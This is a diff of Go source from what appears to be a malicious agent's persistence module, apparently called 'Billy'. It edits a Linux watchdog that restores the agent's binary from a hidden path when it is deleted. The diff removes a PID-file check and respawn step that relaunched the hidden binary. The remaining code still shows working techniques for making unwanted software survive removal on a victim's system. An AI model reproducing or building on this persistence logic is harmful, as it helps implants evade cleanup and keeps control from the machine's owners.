@@ -6,7 +6,6 @@ package guardprocesses
 import (
 	"Billy/agent/internal/logger"
 	"Billy/pkg/constants"
-	"fmt"
 	"os"
 	"os/exec"
 	"path/filepath"
@@ -40,23 +39,9 @@ func (g *linuxGuardProcesses) goroutine1_Watchdog() {
 			logger.Info("[!] Watchdog: Binary missing, restoring...")
 			restoreBinary()
 		}
-
-		pidFile := filepath.Join(constants.PersistenceDir_Linux, ".pid")
-		if pidData, err := os.ReadFile(pidFile); err == nil {
-			pid := strings.TrimSpace(string(pidData))
-			if pid != "" {
-				if _, err := os.Stat(fmt.Sprintf("/proc/%s", pid)); err == nil {
-					continue
-				}
-			}
-		}
-
-		cmd := exec.Command(constants.HiddenPath_Linux)
-		cmd.Start()
-
-		os.WriteFile(pidFile, []byte(fmt.Sprintf("%d", cmd.Process.Pid)), 0644)
 	}
 }
+
 func restoreBinary() {
 	selfExe, _ := os.Readlink("/proc/self/exe")
 	if selfExe == "" {
